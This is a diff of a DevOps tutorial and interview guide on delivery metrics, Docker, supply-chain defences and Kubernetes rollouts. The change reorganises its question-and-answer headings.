@@ -86,6 +86,8 @@ Why DevOps exists, how to measure delivery flow, and the two developer habits ev
 
 ## 1. The Delivery Loop & DORA Metrics
 
+### Theory
+
 - **Deploy frequency** `on demand` <!-- great -->
 - **Change lead time** `hours, not weeks` <!-- great -->
 - **Recovery time** `< 1 hour` <!-- great -->
@@ -158,13 +160,15 @@ print(f"Time to restore: {mttr} min")            # Time to restore: 18 min
 >
 > **Never optimise deploy frequency in isolation.** Splitting one risky release into five empty deploys improves the number and nothing else. Always read the five DORA metrics together.
 
-**Interview question**
+### Questions
 
-*Your team ships every two weeks in a four-hour manual maintenance window. Leadership asks you to "deploy daily". Where do you start, and what do you refuse to do first?*
+1. Moving to daily deploys: where to start and what to refuse
+
+Your team ships every two weeks in a four-hour manual maintenance window. Leadership asks you to "deploy daily". Where do you start, and what do you refuse to do first?
+
+#### 1. Measure Commit-to-Deploy Lead Time **Safe automation comes first**
 
 Refuse to simply run the same four-hour manual release every day — that multiplies risk without removing it. First, measure where time goes across the last ten releases (review wait, flaky CI, manual deploy steps, slow rollback). Fix **reversibility** first (fast, automated rollback), then automate the deploy itself, then shrink the batch size. Daily deploys are the *output* of safe automation, never the starting point.
-
-**Answer — measure commit-to-deploy lead time**
 
 ```bash
 # Commit time of every change that went out with v1.4.1 (compare with the deploy time)
@@ -190,16 +194,16 @@ lead_minutes = int((deployed - authored).total_seconds() // 60)
 print(f"Commit lead time: {lead_minutes} minutes")   # Commit lead time: 42 minutes
 ```
 
-**Interview question**
+2. Deploys doubled but rework tripled. What do you tell management?
 
-*After your team adopted AI coding assistants, deployment frequency doubled and lead time halved. In the same quarter the rework rate went from 8% to 25%. Management wants to celebrate. What do you tell them, and what do you change?*
+After your team adopted AI coding assistants, deployment frequency doubled and lead time halved. In the same quarter the rework rate went from 8% to 25%. Management wants to celebrate. What do you tell them, and what do you change?
+
+#### 1. Separate Planned from Repair Work **Less stable delivery**
 
 1. **What the numbers say**: throughput went up and stability went down. One deploy in four now exists only to repair an earlier one, so a large part of the "doubled frequency" is repair work.
 2. **Why it happens**: writing code became faster, but review, tests and rollout did not. More code reaches the same gates, and the gates let more mistakes through.
 3. **What to change**: keep the changes small (assistants make very large pull requests easy), strengthen the automatic tests on the paths that failed, and put risky changes behind a canary (§32) or a flag (§34).
 4. **What to report**: planned deploys per week next to the rework rate. If planned deploys did not rise, delivery did not get faster.
-
-**Answer — separate planned work from repair work**
 
 ```javascript
 const before = { deploysPerWeek: 20, reworkRate: 0.08 };
@@ -218,6 +222,8 @@ console.log("after:", split(after));     // after: { planned: 30, rework: 10 }
 <a id="2-git-workflow"></a>
 
 ## 2. Trunk-Based Development, PRs & Immutable Artifacts
+
+### Theory
 
 - **Branch lifetime** `< 1–2 days` <!-- great -->
 - **Build rule** `build once, promote digest` <!-- great -->
@@ -261,13 +267,15 @@ docker buildx imagetools create \
 >
 > **Never bake environment config (`API_URL`, database passwords, `NODE_ENV=staging`) into a build artifact.** Doing so forces you to rebuild per environment and destroys the guarantee that production runs what staging verified.
 
-**Interview question**
+### Questions
 
-*Your CI pipeline currently builds a fresh Docker image on the `staging` branch and another fresh image when code merges to `prod`. A bug appears only in production even though the Git diff is empty. How could that happen?*
+1. A bug appears only in production, yet the Git diff is empty
+
+Your CI pipeline currently builds a fresh Docker image on the `staging` branch and another fresh image when code merges to `prod`. A bug appears only in production even though the Git diff is empty. How could that happen?
+
+#### 1. Build Once, Promote by Digest **Two builds, two artifacts**
 
 Two separate builds at different times are not the same artifact. Between the staging build and the production build, a base image referenced by tag only (`python:3.14-slim`), an unlocked transitive dependency, or a system package (`apt-get upgrade`) changed upstream. The fix is to build once on `main`, record the immutable `sha256` digest, run tests against that digest, and deploy that exact digest to staging and production with only runtime environment variables changed.
-
-**Answer — compare immutable promotion vs rebuild-per-env**
 
 ```python
 staging_build = {"commit": "9f4c2a1", "digest": "sha256:aaa111", "openssl": "3.0.13"}
@@ -280,16 +288,16 @@ print("Same Git commit:", same_code)    # Same Git commit: True
 print("Same tested bytes:", same_bytes) # Same tested bytes: False
 ```
 
-**Interview question**
+2. Ship a critical fix when 14 new commits are already on `main`
 
-*Production runs commit `A`. Since then 14 more commits landed on `main`, two of them behind flags that are still off. A critical bug is found in production. Trunk-based development has no long-lived release branch, so how do you ship the fix?*
+Production runs commit `A`. Since then 14 more commits landed on `main`, two of them behind flags that are still off. A critical bug is found in production. Trunk-based development has no long-lived release branch, so how do you ship the fix?
+
+#### 1. Stop the Damage, Fix Forward **Release branch only as exception**
 
 1. **Stop the damage first**: turn the flag off, or roll back to the previous digest if the bug came with the last deploy. Often this ends the emergency.
 2. **Default — fix forward**: write the fix on `main` with a test, let the pipeline run, and deploy `main` with all 14 commits. This is safe when `main` is really always releasable, which is what you pay the small PRs and the flags for.
 3. **Exception — a short release branch**: if one of the 14 commits must not go out yet, create a branch from commit `A`, `git cherry-pick` the fix *from `main`*, build one new image, deploy it, and delete the branch.
 4. **Fix on `main` first, always**. If the fix exists only on the release branch, the next normal deploy brings the bug back. That is the classic hotfix mistake.
-
-**Answer — the exception path as commands**
 
 ```bash
 # The fix is already merged to main as commit f13d42a
@@ -304,6 +312,8 @@ git push origin --delete hotfix/2026-12-08
 <a id="3-dependencies-lockfiles"></a>
 
 ## 3. Reproducible Builds, Lockfiles & Supply-Chain Basics
+
+### Theory
 
 - **Pinning** `commit lockfiles` <!-- great -->
 - **Install in CI** `npm ci` <!-- great -->
@@ -373,7 +383,7 @@ print("Short hash:", actual_sha256[:12])                 # Short hash: 3168e8d8b
 >
 > **Never add `package-lock.json`, `uv.lock`, or `go.sum` to `.gitignore` for applications.** Libraries leave ranges flexible for consumers, but deployable applications *must* commit their lockfiles.
 
-### Install-time attacks and the cool-down rule
+#### Install-time attacks and the cool-down rule
 
 A lockfile stops *silent* changes. It does not help when you update to a version that was malicious from the start. This happened several times on npm since September 2025: attackers took over maintainer accounts, published a new patch version of a popular package, and the package stole tokens from every machine that installed it. Most of these versions were found and removed within hours, which gives you four cheap defences:
 
@@ -393,13 +403,15 @@ npm approve-scripts --allow-scripts-pending
 npm approve-scripts esbuild
 ```
 
-**Interview question**
+### Questions
 
-*Why does `npm ci` delete `node_modules` and fail if `package.json` doesn't match `package-lock.json`, whereas `npm install` silently updates the lockfile?*
+1. Why does `npm ci` fail where `npm install` updates the lockfile?
+
+Why does `npm ci` delete `node_modules` and fail if `package.json` doesn't match `package-lock.json`, whereas `npm install` silently updates the lockfile?
+
+#### 1. Install Strictly from the Lockfile **Fails fast on drift**
 
 `npm install` is a developer convenience for adding or resolving dependencies locally. In CI, silently mutating the lockfile means CI is no longer testing the exact dependency graph the developer committed — and a compromised or broken minor release can slip in unnoticed. `npm ci` enforces reproducibility by installing strictly from the lockfile hashes and failing fast if the manifest and lockfile have drifted.
-
-**Answer — verify lockfile freshness in Python**
 
 ```python
 manifest = {"fastapi": ">=0.115.0", "pydantic": ">=2.9.0"}
@@ -409,16 +421,16 @@ missing = [pkg for pkg in manifest if pkg not in lockfile]
 print("Unlocked packages:", missing)   # Unlocked packages: []
 ```
 
-**Interview question**
+2. A patch update steals secrets. Which defences would have helped?
 
-*CI runs `npm ci`. On Tuesday Renovate opens a PR that updates a logging library from `4.1.2` to `4.1.3`; the tests are green and it is merged. On Wednesday it becomes known that `4.1.3` steals environment variables in a `postinstall` script. Which of these would have helped: the lockfile, `npm ci`, the integrity hash, a cool-down, blocked install scripts?*
+CI runs `npm ci`. On Tuesday Renovate opens a PR that updates a logging library from `4.1.2` to `4.1.3`; the tests are green and it is merged. On Wednesday it becomes known that `4.1.3` steals environment variables in a `postinstall` script. Which of these would have helped: the lockfile, `npm ci`, the integrity hash, a cool-down, blocked install scripts?
+
+#### 1. Cool-Down and Blocked Install Scripts **Lockfile does not help**
 
 1. **Lockfile, `npm ci`, integrity hash — no.** They guarantee that you install exactly what the PR recorded. The PR recorded the malicious version, so all three worked as designed.
 2. **Cool-down of a few days — yes.** Renovate would not have proposed a version that was one day old, and the registry had removed it before the waiting time was over.
 3. **Blocked install scripts — yes for this attack.** The payload never runs during the install. It would still run if the malicious code sat in the library itself and your app imported it.
 4. **What to do now**: treat every machine that installed `4.1.3` as compromised, including the CI runner that tested the PR *before* the merge. Rotate every secret that was in its environment, then pin `4.1.2` and rebuild.
-
-**Answer — a cool-down check, the rule in ten lines**
 
 ```javascript
 const DAY = 24 * 60 * 60 * 1000;
@@ -444,6 +456,8 @@ What a container actually is under the hood, how to write fast, slim Dockerfiles
 <a id="4-containers"></a>
 
 ## 4. What a Container Actually Is
+
+### Theory
 
 - **Start time** `under a second` <!-- great -->
 - **Kernel** `shared with host` <!-- ok -->
@@ -489,13 +503,15 @@ docker run --rm --memory=256m alpine cat /sys/fs/cgroup/memory.max
 >
 > **A Linux container image cannot run natively on a Windows kernel, and an `arm64` image (Apple Silicon) will not run natively on `amd64` servers.** Always verify target architecture (`linux/amd64` vs `linux/arm64`) before pushing to production.
 
-**Interview question**
+### Questions
 
-*A teammate asks: "Why use Docker when we already have VMs — aren't VMs more secure?" How do you answer?*
+1. Why use Docker when VMs already exist and seem more secure?
+
+A teammate asks: "Why use Docker when we already have VMs — aren't VMs more secure?" How do you answer?
+
+#### 1. Packaging Versus Isolation **VMs isolate more strongly**
 
 VMs *do* provide a stronger isolation boundary (a hypervisor plus separate kernels), which is why platforms that run untrusted code add a second wall: microVMs like Firecracker (a small VM per container) or gVisor (a user-space kernel that handles the system calls). As an application developer, though, you adopt containers for **packaging and speed**: a small artifact described by a code-reviewed `Dockerfile` that starts in under a second, so CI can bring up your service plus Postgres in seconds. In production, most teams get the best of both worlds by running containers *inside* cloud VMs.
-
-**Answer — inspect container vs host identity in Python**
 
 ```python
 import os, platform
@@ -509,17 +525,17 @@ info = {
 print(info)   # {'kernel_shared': True, 'pid_inside_container': 1, 'memory_limit_mib': 256}
 ```
 
-**Interview question**
+2. Node.js is very slow with `--cpus=1` on a 64-core server. Why?
 
-*You start a container with `--cpus=1` on a 64-core server. Inside it, your Node.js app creates one worker per CPU with `os.cpus().length` and becomes very slow. What happened?*
+You start a container with `--cpus=1` on a 64-core server. Inside it, your Node.js app creates one worker per CPU with `os.cpus().length` and becomes very slow. What happened?
+
+#### 1. Know What the CPU Limit Hides **64 workers, 1 CPU**
 
 1. **`--cpus=1` is a cgroup limit, not a namespace.** It limits how much CPU *time* the container gets. It does not hide the other cores: `/proc/cpuinfo` still shows all of them.
 2. **So the app sees 64 cores and starts 64 workers**, which then share one core of CPU time. You pay for the memory of 64 processes and for constant switching between them, and the kernel stops the whole group whenever the quota is used up (§18).
 3. **The fix is to set the number yourself**: pass the worker count as configuration, next to the CPU limit in the same file. Some runtimes read the cgroup limit (the JVM, Go since 1.25), others do not, so do not guess.
 
 The measurement below was made on a 4-core machine with a limit of one CPU:
-
-**Answer — what the runtime reports under a CPU limit**
 
 ```bash
 docker run --rm --cpus=1 node:26-alpine node -p 'require("os").cpus().length'
@@ -543,6 +559,8 @@ console.log(workers({}));                         // 1
 <a id="5-images-dockerfile"></a>
 
 ## 5. Images, Layers & Writing a Clean Dockerfile
+
+### Theory
 
 - **Image** `read-only layer stack` <!-- great -->
 - **Container** `image + thin writable layer` <!-- good -->
@@ -606,7 +624,7 @@ docker build -t acme/api:dev .
 >
 > **Deleting a file in a later `RUN` instruction does NOT shrink the image.** Layers are immutable: if layer 3 downloads a 200 MB archive and layer 4 runs `rm archive.tar.gz`, layer 3 still ships all 200 MB. Download, unpack, and clean up in the *same* `RUN` command (or use a multi-stage build).
 
-### `.dockerignore` and cache mounts
+#### `.dockerignore` and cache mounts
 
 Two small additions keep builds fast and clean as the project grows:
 
@@ -631,13 +649,15 @@ RUN --mount=type=cache,target=/root/.npm npm ci
 RUN --mount=type=cache,target=/root/.cache/pip pip install -r requirements.txt
 ```
 
-**Interview question**
+### Questions
 
-*Your teammate writes `COPY . .` at the top of the Dockerfile, followed by `RUN npm ci`. Every time they edit one line of `app.js`, CI spends 3 minutes reinstalling npm packages. Why, and how do you fix it?*
+1. Every code edit makes CI reinstall all npm packages. Fix it
+
+Your teammate writes `COPY . .` at the top of the Dockerfile, followed by `RUN npm ci`. Every time they edit one line of `app.js`, CI spends 3 minutes reinstalling npm packages. Why, and how do you fix it?
+
+#### 1. Copy Package Files First **Reinstall only on dependency change**
 
 Because `COPY . .` hashes every file in the build context. Editing `app.js` changes that layer's cache key, invalidating `RUN npm ci` underneath it. Fix it by copying only `package.json` and `package-lock.json` first, running `RUN npm ci`, and only then running `COPY src/ ./src/`. Now `npm ci` only re-runs when dependencies actually change.
-
-**Answer — simulate Docker layer cache invalidation**
 
 ```python
 prev_layers = [("FROM", "py3.12"), ("COPY reqs", "h1"), ("RUN pip", "h1"), ("COPY src", "v1")]
@@ -657,16 +677,16 @@ for prev, curr in zip(prev_layers, curr_layers):
 # COPY src   -> REBUILT
 ```
 
-**Interview question**
+2. `apt-get install` suddenly fails with 404. Explain the layer cache
 
-*A Dockerfile has `RUN apt-get update` on one line and `RUN apt-get install -y curl` on the next. It worked for months. Today you add `git` to the second line and the build fails with `404 Not Found` for a package file. Nothing else changed. Explain it with the layer cache.*
+A Dockerfile has `RUN apt-get update` on one line and `RUN apt-get install -y curl` on the next. It worked for months. Today you add `git` to the second line and the build fails with `404 Not Found` for a package file. Nothing else changed. Explain it with the layer cache.
+
+#### 1. Update and Install in One Layer **Months-old package index**
 
 1. **Line 1 did not run today.** Its text is the same as months ago and nothing before it changed, so the builder reused the cached layer, with a package index that is months old.
 2. **Line 2 did run**, because its text changed. It asked for the exact versions named in the old index, and the mirror deleted those files long ago: 404.
 3. **Fix**: put both in one `RUN`, so they are always cached or executed together, and delete the index in the same layer so it does not add size.
 4. **The general rule**: the cache key of a `RUN` line is its *text* plus the layers below it, not what the network would return. For the same reason a cached `RUN curl https://…/latest.tar.gz` never gets the new file.
-
-**Answer — one layer, no stale index, no extra size**
 
 ```bash
 # Dockerfile
@@ -681,6 +701,8 @@ docker build --pull --no-cache -t acme/api:weekly .
 <a id="6-multi-stage-builds"></a>
 
 ## 6. Multi-Stage Builds, Build Secrets & Slim Images
+
+### Theory
 
 - **Pattern** `builder → runtime stage` <!-- great -->
 - **Size (Node)** `1.85 GB → 258 MB` <!-- great -->
@@ -745,7 +767,7 @@ docker images --format "{{.Repository}}:{{.Tag}} {{.Size}}" acme/web
 >
 > **`ARG NPM_TOKEN` is NOT secret.** `docker history --no-trunc <image>` prints it in clear text next to every `RUN` line that came after it: `RUN |1 NPM_TOKEN=… /bin/sh -c npm ci`. Always use `--mount=type=secret`.
 
-### Choosing the runtime base image
+#### Choosing the runtime base image
 
 The last `FROM` line decides how much foreign software you ship and must keep patched. From largest to smallest, with sizes measured on disk:
 
@@ -758,15 +780,17 @@ The last `FROM` line decides how much foreign software you ship and must keep pa
 
 Whichever you choose, pin it: `node:26-alpine` moves to a new build every few weeks. `FROM node:26-alpine@sha256:…` does not, and Renovate or Dependabot can propose the new digest as a reviewed PR.
 
-**Interview question**
+### Questions
 
-*Why does a Go or Rust service shrink from more than 1 GB to under 20 MB with a multi-stage build, while a Node or Python image stays above 150 MB?*
+1. Why do Go images shrink far more than Node or Python images?
+
+Why does a Go or Rust service shrink from more than 1 GB to under 20 MB with a multi-stage build, while a Node or Python image stays above 150 MB?
+
+#### 1. Ship Only What Runs **Runtime sets the floor**
 
 Go and Rust compile to one self-contained binary, so the final stage can use `scratch` (empty) or `gcr.io/distroless/static` (a few MB) with no interpreter at all. Python and Node still need their runtime (`python:3.14-slim`, `node:26-alpine`) plus its libraries, and that base alone is 180–250 MB on disk. The multi-stage build still removes the compilers, header files, package manager caches and dev dependencies, which is most of the original size.
 
 A note on numbers: `docker images` shows the unpacked size on disk. A registry shows the *compressed* size, which is what a node downloads, and it is about four times smaller here. Compare only numbers of the same kind.
-
-**Answer — inspect image size reduction**
 
 ```javascript
 // Disk size in MB, measured with "docker images"
@@ -788,17 +812,17 @@ savings_pct = (1 - stages["multi_stage_alpine_mb"] / stages["single_stage_mb"]) 
 print(f"Reduction: {savings_pct:.1f}%")   # Reduction: 86.1%
 ```
 
-**Interview question**
+2. A public image leaks an npm token. What is exposed and what now?
 
-*A security scan reports that your public image contains an npm token. The Dockerfile has `ARG NPM_TOKEN`, writes it to `.npmrc`, runs `npm ci`, and deletes `.npmrc` in the next line. The author says: "but I delete the file". What is exposed, and what do you do, in which order?*
+A security scan reports that your public image contains an npm token. The Dockerfile has `ARG NPM_TOKEN`, writes it to `.npmrc`, runs `npm ci`, and deletes `.npmrc` in the next line. The author says: "but I delete the file". What is exposed, and what do you do, in which order?
+
+#### 1. Revoke First, Then Fix Build **Deleted files stay in layers**
 
 1. **The file is still there.** The layer that created `.npmrc` was finished before the next `RUN` started. Deleting it later only hides it (§18). Anyone can unpack that layer.
 2. **The argument is there too**, in the build history. Even if everything happened in one `RUN`, the token would still be visible.
 3. **First revoke the token.** The image is public and may be copied anywhere, so deleting the tag does not help.
 4. **Then fix the build** with a secret mount, rebuild, and delete the old tags.
 5. **Then prevent it**: use a read-only token that can only install, and scan images in CI (`trivy image --scanners secret`).
-
-**Answer — reproduce the leak with a harmless value**
 
 ```bash
 printf 'FROM alpine:3.23\nARG NPM_TOKEN\nRUN echo installing\n' \
@@ -811,6 +835,8 @@ docker history --no-trunc argtest --format '{{.CreatedBy}}' | head -2
 <a id="7-ports-volumes-compose"></a>
 
 ## 7. Ports, Volumes & Docker Compose
+
+### Theory
 
 - **Bind address** `0.0.0.0 inside the container` <!-- great -->
 - **Publish flag** `-p host:container` <!-- good -->
@@ -900,13 +926,15 @@ docker compose down
 >
 > **`depends_on` without `condition: service_healthy` only waits for the container to start, not for Postgres to accept connections.** Always pair `depends_on` with a `healthcheck` so your app does not crash on boot with `connection refused`.
 
-**Interview question**
+### Questions
 
-*Your FastAPI container is running (`docker ps` shows `Up 2 minutes` and `0.0.0.0:8000->8000/tcp`), yet `curl http://localhost:8000/health` returns `Empty reply from server` or `Connection reset by peer`. What is the most likely bug?*
+1. The container is up but `curl` gets an empty reply. Find the bug
+
+Your FastAPI container is running (`docker ps` shows `Up 2 minutes` and `0.0.0.0:8000->8000/tcp`), yet `curl http://localhost:8000/health` returns `Empty reply from server` or `Connection reset by peer`. What is the most likely bug?
+
+#### 1. Bind to All Interfaces **Listening on 127.0.0.1 only**
 
 The server inside the container is almost certainly listening on `127.0.0.1:8000` (the default for many dev servers like Flask, Vite, and uvicorn) instead of `0.0.0.0:8000`. Because the container has its own network namespace, Docker's port forwarder delivers the connection to the container's `eth0` address, where nobody listens, so the connection is reset. Bind to `0.0.0.0` and it works. (`127.0.0.1` inside the container is only reachable from inside that container.)
-
-**Answer — verify container bind address**
 
 ```bash
 # Check which interface the process inside the container is bound to
@@ -915,17 +943,17 @@ docker exec api ss -tlnp
 # LISTEN  0       128     0.0.0.0:8000         0.0.0.0:*
 ```
 
-**Interview question**
+2. Upgrade Postgres from 16 to 18 in Compose without losing data
 
-*Your Compose file has used `postgres:16-alpine` for a year with the volume `pgdata:/var/lib/postgresql/data`. You change the tag to `18-alpine` and run `docker compose up -d`. The database container exits immediately. Two things changed. Which, and how do you upgrade without losing the data?*
+Your Compose file has used `postgres:16-alpine` for a year with the volume `pgdata:/var/lib/postgresql/data`. You change the tag to `18-alpine` and run `docker compose up -d`. The database container exits immediately. Two things changed. Which, and how do you upgrade without losing the data?
+
+#### 1. Dump and Restore into New Volume **New version and new path**
 
 1. **The files are from another major version.** Postgres can never start on the data directory of a different major version. With 17 you would see `FATAL: database files are incompatible with server`.
 2. **The image moved its data directory.** Since version 18 the official image stores data in `/var/lib/postgresql/18/docker` and expects the volume at `/var/lib/postgresql`. It refuses to start when it finds the old mount, so that you do not silently get an empty database.
 3. **Nothing is lost.** The volume still holds the version 16 files. Set the tag back to `16-alpine` and the old database is there again.
 4. **Upgrade path for a small database**: dump with the old version, start the new version with a *new* volume, restore. For a large one use `pg_upgrade`.
 5. **The lesson for tags**: a major version tag of a database is part of your data format. Never use `postgres:latest`, because then this happens on a random day.
-
-**Answer — dump and restore into a new volume**
 
 ```bash
 # 1. Still on 16: write a dump to the host
@@ -943,6 +971,8 @@ docker volume rm app_pgdata
 <a id="8-docker-debugging"></a>
 
 ## 8. Signals, Graceful Shutdown & Debugging Containers
+
+### Theory
 
 - **Stop sequence** `SIGTERM → wait 10 s → SIGKILL` <!-- great -->
 - **Exec form** `CMD ["node", "server.js"]` <!-- great -->
@@ -1052,13 +1082,15 @@ docker run --rm -it --entrypoint /bin/sh acme/api:dev
 >
 > **Writing logs to `/var/log/app.log` inside a container makes `docker logs` blind and slowly fills the disk.** Always log to `stdout` and `stderr`. On a plain Docker host you must also switch on rotation, because the default `json-file` driver keeps everything forever: set `"log-opts": { "max-size": "10m", "max-file": "3" }` in `/etc/docker/daemon.json`. In Kubernetes the kubelet rotates container logs for you.
 
-**Interview question**
+### Questions
 
-*Every time you deploy your Node.js app, `docker stop` takes exactly 10 seconds before exiting with code 137, and users see 502 errors. What are the two things you check first?*
+1. `docker stop` takes 10 seconds and exits 137. What do you check?
+
+Every time you deploy your Node.js app, `docker stop` takes exactly 10 seconds before exiting with code 137, and users see 502 errors. What are the two things you check first?
+
+#### 1. Exec Form and Signal Handler **SIGTERM never handled**
 
 First, check the `Dockerfile` `CMD`/`ENTRYPOINT`: if it uses shell form or starts through a wrapper (`CMD npm start`), a shell or `npm` is PID 1 and your app may never see the `SIGTERM`. Switch to exec form (`CMD ["node", "server.js"]`). Second, check whether the Node process actually registers a `process.on("SIGTERM", ...)` listener that calls `server.close()` and closes open keep-alive sockets before exiting with `0`.
-
-**Answer — Node.js graceful shutdown handler**
 
 ```javascript
 let accepting = true;
@@ -1072,16 +1104,16 @@ shutdown("SIGTERM");
 console.log("Accepting new traffic:", accepting);   // Accepting new traffic: false
 ```
 
-**Interview question**
+2. Exec form is used, but every stop still ends with code 137. Why?
 
-*A colleague already uses exec form. `docker exec api ps` shows `node server.js` as PID 1, so the signal clearly reaches Node. Still every stop takes ten seconds and ends with 137. On the laptop, `kill <pid>` ends the same program immediately. Why the difference, and what are the two possible fixes?*
+A colleague already uses exec form. `docker exec api ps` shows `node server.js` as PID 1, so the signal clearly reaches Node. Still every stop takes ten seconds and ends with 137. On the laptop, `kill <pid>` ends the same program immediately. Why the difference, and what are the two possible fixes?
+
+#### 1. Handle Signals as PID 1 **Unhandled signal is dropped**
 
 1. **On the laptop** the process is a normal process. It has no handler for `SIGTERM`, so the kernel applies the default action: terminate.
 2. **In the container** it is PID 1 of its PID namespace. The kernel protects PID 1: a signal without a handler is simply dropped. After ten seconds Docker sends `SIGKILL`, which cannot be ignored: 137.
 3. **Fix A, the right one for a server**: install a handler that drains and exits (see the code in the theory part). You get exit code 0 and no broken requests.
 4. **Fix B, for tools you cannot change**: run a tiny init as PID 1 with `docker run --init`, or `tini` in the image. The init forwards the signal and your process is no longer PID 1, so the default action works again. You get a fast stop with exit code 143, but open requests are still cut off.
-
-**Answer — see both effects**
 
 ```bash
 docker run -d --name api node:26-alpine node -e 'setInterval(() => {}, 1000)'
@@ -1102,6 +1134,8 @@ What an application developer actually writes in Kubernetes — Deployments with
 <a id="9-k8s-reconcile"></a>
 
 ## 9. Kubernetes & the Reconciliation Loop
+
+### Theory
 
 - **Model** `declarative` <!-- great -->
 - **You write** `spec (desired state)` <!-- great -->
@@ -1168,13 +1202,15 @@ kubectl rollout status deployment/checkout-api --timeout=120s
 >
 > **Never rely on `kubectl edit` in production as a permanent fix.** If your cluster uses GitOps (or the next CI deploy runs), your manual edit will be overwritten silently to match Git. Always commit fixes back to Git.
 
-**Interview question**
+### Questions
 
-*You run `kubectl apply -f deployment.yaml` and it exits with code 0. Does that mean your new code is serving live traffic?*
+1. `kubectl apply` exits with 0. Is the new code serving traffic?
+
+You run `kubectl apply -f deployment.yaml` and it exits with code 0. Does that mean your new code is serving live traffic?
+
+#### 1. Verify the Rollout Converges **Only the spec is saved**
 
 No. Exit code 0 only means the API server authenticated you, validated the YAML schema, and persisted your `spec` into `etcd`. From there, the Deployment controller creates a ReplicaSet, the ReplicaSet controller creates Pods, the Scheduler assigns them to nodes, and the `kubelet` pulls the image and runs readiness probes. Any of those asynchronous steps can fail. Always verify convergence with `kubectl rollout status`.
-
-**Answer — model a reconciliation loop in Python**
 
 ```python
 desired_replicas = 3
@@ -1188,17 +1224,17 @@ while len(actual_pods) < desired_replicas:
 print("Converged:", actual_pods)   # Converged: ['api-1', 'api-2', 'api-3']
 ```
 
-**Interview question**
+2. Pull one odd Pod out of traffic with a single `kubectl` command
 
-*One of six Pods of a Deployment behaves strangely: it uses a lot of memory and answers slowly. You want to stop traffic to it at once, keep it running for investigation, and keep full capacity. You are allowed one `kubectl` command. Which one, and why does it work?*
+One of six Pods of a Deployment behaves strangely: it uses a lot of memory and answers slowly. You want to stop traffic to it at once, keep it running for investigation, and keep full capacity. You are allowed one `kubectl` command. Which one, and why does it work?
+
+#### 1. Relabel to Quarantine the Pod **Full capacity, Pod kept**
 
 1. **Change the label**: `kubectl label pod <pod> app=orders-api-quarantine --overwrite`.
 2. **The Service** selects Pods by label. The Pod no longer matches, so it leaves the EndpointSlice and gets no new requests.
 3. **The ReplicaSet** also selects by label. It now counts five Pods instead of six and creates a replacement.
 4. **The strange Pod keeps running**, because no controller owns it any more. You can take a heap dump, read `/proc`, or attach a debug container as long as you like. Delete it by hand when you are finished.
 5. **What this shows**: Kubernetes objects are not nested in each other. They are connected only by labels and by controllers that keep counting.
-
-**Answer — what the cluster shows a few seconds later**
 
 ```bash
 kubectl label pod orders-api-5ff67cf47f-87mds app=orders-api-quarantine --overwrite
@@ -1214,6 +1250,8 @@ kubectl get pods -L app
 <a id="10-pods-deployments"></a>
 
 ## 10. Pods, Deployments & Rolling Updates
+
+### Theory
 
 - **Pod** `smallest deployable unit` <!-- good -->
 - **Deployment** `manages ReplicaSets & rollouts` <!-- great -->
@@ -1282,13 +1320,15 @@ kubectl rollout undo deployment/orders-api
 >
 > **Pods are cattle, not pets.** Never SSH into a Pod to patch code or store local files inside it — Kubernetes can evict and replace any Pod at any moment.
 
-**Interview question**
+### Questions
 
-*With `replicas: 4`, `maxSurge: 1`, and `maxUnavailable: 0`, what is the maximum number of Pods running during a rolling update, and what happens if the first new Pod never becomes Ready?*
+1. Find the Pod limit during a rollout and what a stuck Pod does
+
+With `replicas: 4`, `maxSurge: 1`, and `maxUnavailable: 0`, what is the maximum number of Pods running during a rolling update, and what happens if the first new Pod never becomes Ready?
+
+#### 1. Apply Surge and Unavailable Bounds **At most 5 Pods**
 
 The Deployment controller allows at most `4 + 1 = 5` Pods: four old Ready Pods plus one new Pod that is starting. (Old Pods that are already *terminating* are not counted, so for a short time the node can hold a few more. Leave some spare room.) If the new Pod never becomes Ready, the rollout **freezes right there**: Kubernetes does not remove any of the four healthy old Pods, so users notice nothing. After `progressDeadlineSeconds` (default 600) the Deployment gets the condition `Progressing=False` and `kubectl rollout status` ends with an error, which is what makes your pipeline fail. Kubernetes does **not** roll back by itself.
-
-**Answer — compute rolling update bounds**
 
 ```python
 replicas, max_surge, max_unavail = 4, 1, 0
@@ -1297,17 +1337,17 @@ min_ready = replicas - max_unavail
 print(f"Max pods: {max_total}, Min ready: {min_ready}")   # Max pods: 5, Min ready: 4
 ```
 
-**Interview question**
+2. Work out the default rollout limits for 4, 10 and 1 replicas
 
-*You wrote no `strategy` block at all, so the defaults `maxSurge: 25%` and `maxUnavailable: 25%` apply. How many Pods can be missing and how many can be extra during a rollout with 4 replicas, with 10 replicas, and with 1 replica?*
+You wrote no `strategy` block at all, so the defaults `maxSurge: 25%` and `maxUnavailable: 25%` apply. How many Pods can be missing and how many can be extra during a rollout with 4 replicas, with 10 replicas, and with 1 replica?
+
+#### 1. Round Surge Up, Unavailable Down **Small sets feel rounding most**
 
 1. **The rounding rule**: `maxSurge` is rounded **up**, `maxUnavailable` is rounded **down**.
 2. **4 replicas**: 1 extra and 1 missing. For a moment only three Pods serve traffic: 75% of your capacity.
 3. **10 replicas**: 2.5 becomes 3 extra and 2 missing, so 8 Pods must always be available.
 4. **1 replica**: 0.25 becomes 1 extra and 0 missing. The new Pod must be Ready before the old one goes, so even one replica rolls without a gap (but it does not survive a node failure).
 5. **When it matters**: with 25% missing, a service that runs at 85% load in peak time is overloaded during every deploy. For user-facing services set `maxUnavailable: 0`.
-
-**Answer — the rounding in code**
 
 ```javascript
 const limits = (replicas, surgePct = 25, unavailablePct = 25) => {
@@ -1321,8 +1361,6 @@ for (const n of [1, 4, 10]) console.log(n, limits(n));
 // 4 { maxPods: 5, minAvailable: 3 }
 // 10 { maxPods: 13, minAvailable: 8 }
 ```
-
-**Answer — what a frozen rollout looks like**
 
 ```bash
 kubectl rollout status deployment/orders-api
@@ -1338,6 +1376,8 @@ kubectl get pods -l app=orders-api
 <a id="11-probes-resources"></a>
 
 ## 11. Probes, Requests, Limits & OOMKilled
+
+### Theory
 
 - **Readiness** `can it take traffic?` <!-- great -->
 - **Liveness** `is it deadlocked?` <!-- good -->
@@ -1406,7 +1446,7 @@ kubectl describe pod orders-api-7f9b6c-x2k9p | grep -A 5 "Last State"
 >
 > **Never check downstream dependencies (Postgres, Redis, third-party APIs) in a `livenessProbe`.** If Postgres blips for 10 seconds, every Pod fails liveness, Kubernetes restarts your whole fleet simultaneously, and when Postgres recovers it gets crushed by a thundering herd of cold starts.
 
-### Changing CPU and memory without a restart
+#### Changing CPU and memory without a restart
 
 Until recently, new `requests` or `limits` always meant a new Pod. Since Kubernetes 1.35 the **in-place resize** is stable: you change the resources of a *running* Pod and the kubelet adjusts the cgroup.
 
